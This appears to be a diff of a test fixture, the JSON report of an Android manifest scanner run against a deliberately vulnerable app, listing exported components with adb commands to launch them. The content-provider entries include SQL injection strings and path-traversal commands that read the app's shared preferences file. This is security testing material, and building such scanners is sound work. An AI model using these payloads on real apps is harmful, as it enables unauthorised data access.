@@ -2,9 +2,13 @@
   "schema_version": 2,
   "tool": {
     "name": "AndroidManifestExplorer",
-    "version": "2.3.0"
+    "version": "2.4.0"
   },
   "package": "com.manifestexploitable.app",
+  "input": {
+    "kind": "xml",
+    "resources": false
+  },
   "sdk": {
     "minSdkVersion": 21,
     "targetSdkVersion": 30,
@@ -71,10 +75,10 @@
     ]
   },
   "summary": {
-    "components": 11,
+    "components": 12,
     "critical": 10,
-    "warn": 3,
-    "info": 4,
+    "warn": 4,
+    "info": 5,
     "hidden": {
       "sdk": 1
     }
@@ -177,6 +181,14 @@
       "line": 25
     },
     {
+      "rule_id": "exported-without-permission",
+      "severity": "warn",
+      "message": "Exported activity with no permission: any app can start it. Disabled in the manifest: reachable only once the app enables it at runtime.",
+      "component": "com.manifestexploitable.app.HiddenDebugActivity",
+      "type": "activity",
+      "line": 79
+    },
+    {
       "rule_id": "undeclared-permission",
       "severity": "warn",
       "message": "Protected by com.manifestexploitable.app.VIEW_TRANSACTIONS, which the app doesn't declare: another app can declare it first and grant it to itself (permission squatting).",
@@ -201,6 +213,14 @@
       "line": 25
     },
     {
+      "rule_id": "sms-receiver",
+      "severity": "info",
+      "message": "Receives incoming SMS, including one-time codes.",
+      "component": "com.manifestexploitable.app.SmsInterceptReceiver",
+      "type": "receiver",
+      "line": 89
+    },
+    {
       "rule_id": "launcher-activity",
       "severity": "info",
       "message": "Launcher activity: exported on purpose so the launcher can start it.",
@@ -222,6 +242,7 @@
       "type": "activity",
       "name": "com.manifestexploitable.app.TransferActivity",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "critical",
       "protection": "none",
       "rule_id": "exported-without-permission",
@@ -232,12 +253,17 @@
       "permission": null,
       "permission_source": null,
       "intent_filters": [],
-      "adb_command": "adb shell am start -n com.manifestexploitable.app/com.manifestexploitable.app.TransferActivity"
+      "adb_command": "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.TransferActivity\"",
+      "adb_commands": [
+        "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.TransferActivity\""
+      ],
+      "command_notes": []
     },
     {
       "type": "activity",
       "name": "com.manifestexploitable.app.DeepLinkActivity",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "critical",
       "protection": "none",
       "rule_id": "exported-without-permission",
@@ -267,13 +293,18 @@
           ]
         }
       ],
-      "adb_command": "adb shell am start -n com.manifestexploitable.app/com.manifestexploitable.app.DeepLinkActivity",
+      "adb_command": "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.DeepLinkActivity\"",
+      "adb_commands": [
+        "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.DeepLinkActivity\""
+      ],
+      "command_notes": [],
       "deep_links": [
         {
           "uri": "manifestexploitable://open/transfer",
           "test_uri": "manifestexploitable://open/transfer",
           "action": "android.intent.action.VIEW",
           "has_default_category": true,
+          "auto_verify": false,
           "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'manifestexploitable://open/transfer' com.manifestexploitable.app\""
         },
         {
@@ -281,6 +312,7 @@
           "test_uri": "https://manifestexploitable.com/account/test",
           "action": "android.intent.action.VIEW",
           "has_default_category": true,
+          "auto_verify": false,
           "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'https://manifestexploitable.com/account/test' com.manifestexploitable.app\""
         }
       ]
@@ -289,6 +321,7 @@
       "type": "activity",
       "name": "com.manifestexploitable.app.AdminPanelActivity",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "critical",
       "protection": "normal",
       "rule_id": "normal-permission",
@@ -299,12 +332,19 @@
       "permission": "com.manifestexploitable.app.ACCESS_ACCOUNTS",
       "permission_source": "component",
       "intent_filters": [],
-      "adb_command": "adb shell am start -n com.manifestexploitable.app/com.manifestexploitable.app.AdminPanelActivity"
+      "adb_command": "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.AdminPanelActivity\"",
+      "adb_commands": [
+        "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.AdminPanelActivity\""
+      ],
+      "command_notes": [
+        "Needs com.manifestexploitable.app.ACCESS_ACCOUNTS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
+      ]
     },
     {
       "type": "receiver",
       "name": "com.manifestexploitable.app.SmsInterceptReceiver",
       "exported_reason": "intent-filter",
+      "enabled": true,
       "severity": "critical",
       "protection": "none",
       "rule_id": "exported-without-permission",
@@ -320,12 +360,21 @@
           ]
         }
       ],
-      "adb_command": "adb shell am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.SmsInterceptReceiver"
+      "adb_command": "adb shell \"am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.SmsInterceptReceiver -a android.provider.Telephony.SMS_RECEIVED\"",
+      "adb_commands": [
+        "adb shell \"am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.SmsInterceptReceiver -a android.provider.Telephony.SMS_RECEIVED\"",
+        "adb shell \"am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.SmsInterceptReceiver\""
+      ],
+      "command_notes": [
+        "Protected broadcast: only the system may send android.provider.Telephony.SMS_RECEIVED. adb shell gets a SecurityException for it; run the command as root (for example on an emulator).",
+        "The last command sends no action, so adb can run it, but receivers that check the action ignore it."
+      ]
     },
     {
       "type": "receiver",
       "name": "com.manifestexploitable.app.AdminCommandReceiver",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "critical",
       "protection": "none",
       "rule_id": "exported-without-permission",
@@ -335,12 +384,17 @@
       "permission": null,
       "permission_source": null,
       "intent_filters": [],
-      "adb_command": "adb shell am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.AdminCommandReceiver"
+      "adb_command": "adb shell \"am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.AdminCommandReceiver\"",
+      "adb_commands": [
+        "adb shell \"am broadcast -n com.manifestexploitable.app/com.manifestexploitable.app.AdminCommandReceiver\""
+      ],
+      "command_notes": []
     },
     {
       "type": "service",
       "name": "com.manifestexploitable.app.DataSyncService",
       "exported_reason": "intent-filter",
+      "enabled": true,
       "severity": "critical",
       "protection": "none",
       "rule_id": "exported-without-permission",
@@ -356,12 +410,20 @@
           ]
         }
       ],
-      "adb_command": "adb shell am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.DataSyncService"
+      "adb_command": "adb shell \"am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.DataSyncService -a com.manifestexploitable.app.action.SYNC\"",
+      "adb_commands": [
+        "adb shell \"am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.DataSyncService -a com.manifestexploitable.app.action.SYNC\"",
+        "adb shell \"am start-foreground-service -n com.manifestexploitable.app/com.manifestexploitable.app.DataSyncService -a com.manifestexploitable.app.action.SYNC\""
+      ],
+      "command_notes": [
+        "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app."
+      ]
     },
     {
       "type": "provider",
       "name": "com.manifestexploitable.app.AccountsProvider",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "critical",
       "protection": "none",
       "rule_id": "exported-without-permission",
@@ -376,15 +438,18 @@
       "authorities": [
         "com.manifestexploitable.app.accounts"
       ],
-      "adb_command": "adb shell content query --uri content://com.manifestexploitable.app.accounts/",
-      "sqli_test": "adb shell content query --uri content://com.manifestexploitable.app.accounts/ --where \"1=1\"",
-      "lfi_test": "adb shell content read --uri content://com.manifestexploitable.app.accounts/../../../../../../data/data/com.manifestexploitable.app/databases/",
+      "adb_command": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/\"",
+      "sqli_test": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/ --where '1=1'\"",
+      "lfi_test": "adb shell \"content read --uri content://com.manifestexploitable.app.accounts/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml\"",
       "commands": [
         {
           "authority": "com.manifestexploitable.app.accounts",
-          "adb_command": "adb shell content query --uri content://com.manifestexploitable.app.accounts/",
-          "sqli_test": "adb shell content query --uri content://com.manifestexploitable.app.accounts/ --where \"1=1\"",
-          "lfi_test": "adb shell content read --uri content://com.manifestexploitable.app.accounts/../../../../../../data/data/com.manifestexploitable.app/databases/"
+          "adb_command": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/\"",
+          "sqli_test": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/ --where '1=1'\"",
+          "sqli_error_test": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/ --where \\\"'\\\"\"",
+          "sqli_projection_test": "adb shell \"content query --uri content://com.manifestexploitable.app.accounts/ --projection '* FROM sqlite_master--'\"",
+          "lfi_test": "adb shell \"content read --uri content://com.manifestexploitable.app.accounts/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml\"",
+          "lfi_encoded_test": "adb shell \"content read --uri content://com.manifestexploitable.app.accounts/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2Fcom.manifestexploitable.app%2Fshared_prefs%2Fcom.manifestexploitable.app_preferences.xml\""
         }
       ],
       "path_permissions": [
@@ -404,6 +469,7 @@
       "type": "provider",
       "name": "com.manifestexploitable.app.UserDataProvider",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "critical",
       "protection": "none",
       "rule_id": "exported-without-permission",
@@ -418,22 +484,47 @@
       "authorities": [
         "com.manifestexploitable.app.userdata"
       ],
-      "adb_command": "adb shell content query --uri content://com.manifestexploitable.app.userdata/",
-      "sqli_test": "adb shell content query --uri content://com.manifestexploitable.app.userdata/ --where \"1=1\"",
-      "lfi_test": "adb shell content read --uri content://com.manifestexploitable.app.userdata/../../../../../../data/data/com.manifestexploitable.app/databases/",
+      "adb_command": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/\"",
+      "sqli_test": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/ --where '1=1'\"",
+      "lfi_test": "adb shell \"content read --uri content://com.manifestexploitable.app.userdata/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml\"",
       "commands": [
         {
           "authority": "com.manifestexploitable.app.userdata",
-          "adb_command": "adb shell content query --uri content://com.manifestexploitable.app.userdata/",
-          "sqli_test": "adb shell content query --uri content://com.manifestexploitable.app.userdata/ --where \"1=1\"",
-          "lfi_test": "adb shell content read --uri content://com.manifestexploitable.app.userdata/../../../../../../data/data/com.manifestexploitable.app/databases/"
+          "adb_command": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/\"",
+          "sqli_test": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/ --where '1=1'\"",
+          "sqli_error_test": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/ --where \\\"'\\\"\"",
+          "sqli_projection_test": "adb shell \"content query --uri content://com.manifestexploitable.app.userdata/ --projection '* FROM sqlite_master--'\"",
+          "lfi_test": "adb shell \"content read --uri content://com.manifestexploitable.app.userdata/../../../../../../../../data/data/com.manifestexploitable.app/shared_prefs/com.manifestexploitable.app_preferences.xml\"",
+          "lfi_encoded_test": "adb shell \"content read --uri content://com.manifestexploitable.app.userdata/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2Fcom.manifestexploitable.app%2Fshared_prefs%2Fcom.manifestexploitable.app_preferences.xml\""
         }
       ]
+    },
+    {
+      "type": "activity",
+      "name": "com.manifestexploitable.app.HiddenDebugActivity",
+      "exported_reason": "explicit",
+      "enabled": false,
+      "severity": "warn",
+      "protection": "none",
+      "rule_id": "exported-without-permission",
+      "message": "Exported activity with no permission: any app can start it. Disabled in the manifest: reachable only once the app enables it at runtime.",
+      "sdk": false,
+      "launcher": false,
+      "line": 79,
+      "permission": null,
+      "permission_source": null,
+      "intent_filters": [],
+      "adb_command": "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.HiddenDebugActivity\"",
+      "adb_commands": [
+        "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.HiddenDebugActivity\""
+      ],
+      "command_notes": []
     },
     {
       "type": "service",
       "name": "com.manifestexploitable.app.RemoteControlService",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "warn",
       "protection": "undeclared",
       "rule_id": "undeclared-permission",
@@ -443,12 +534,21 @@
       "permission": "com.manifestexploitable.app.VIEW_TRANSACTIONS",
       "permission_source": "component",
       "intent_filters": [],
-      "adb_command": "adb shell am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.RemoteControlService"
+      "adb_command": "adb shell \"am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.RemoteControlService\"",
+      "adb_commands": [
+        "adb shell \"am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.RemoteControlService\"",
+        "adb shell \"am start-foreground-service -n com.manifestexploitable.app/com.manifestexploitable.app.RemoteControlService\""
+      ],
+      "command_notes": [
+        "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
+        "Needs com.manifestexploitable.app.VIEW_TRANSACTIONS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
+      ]
     },
     {
       "type": "activity",
       "name": "com.manifestexploitable.app.MainActivity",
       "exported_reason": "intent-filter",
+      "enabled": true,
       "severity": "info",
       "protection": "none",
       "rule_id": "launcher-activity",
@@ -468,12 +568,17 @@
           ]
         }
       ],
-      "adb_command": "adb shell am start -n com.manifestexploitable.app/com.manifestexploitable.app.MainActivity"
+      "adb_command": "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.MainActivity -a android.intent.action.MAIN -c android.intent.category.LAUNCHER\"",
+      "adb_commands": [
+        "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.MainActivity -a android.intent.action.MAIN -c android.intent.category.LAUNCHER\""
+      ],
+      "command_notes": []
     },
     {
       "type": "service",
       "name": "com.manifestexploitable.app.SyncJobService",
       "exported_reason": "explicit",
+      "enabled": true,
       "severity": "info",
       "protection": "signature",
       "rule_id": "system-permission",
@@ -483,7 +588,15 @@
       "permission": "android.permission.BIND_JOB_SERVICE",
       "permission_source": "component",
       "intent_filters": [],
-      "adb_command": "adb shell am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.SyncJobService"
+      "adb_command": "adb shell \"am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.SyncJobService\"",
+      "adb_commands": [
+        "adb shell \"am startservice -n com.manifestexploitable.app/com.manifestexploitable.app.SyncJobService\"",
+        "adb shell \"am start-foreground-service -n com.manifestexploitable.app/com.manifestexploitable.app.SyncJobService\""
+      ],
+      "command_notes": [
+        "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
+        "Needs android.permission.BIND_JOB_SERVICE. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
+      ]
     }
   ]
 }
